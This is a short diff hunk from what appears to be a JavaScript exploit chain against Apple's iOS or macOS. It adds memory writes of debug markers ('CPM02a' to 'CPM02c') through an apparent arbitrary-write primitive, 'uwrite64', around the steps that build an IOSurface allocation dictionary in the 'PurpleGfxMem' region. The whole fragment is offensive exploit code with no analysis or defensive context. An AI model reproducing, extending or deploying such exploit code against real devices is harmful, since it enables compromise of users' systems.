@@ -698,8 +698,11 @@
     let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
     let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032610000n); // "CPM02a"
     res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032620000n); // "CPM02b"
     let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032630000n); // "CPM02c"
     res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0"
     let surface = IOSurfaceCreate(dict);
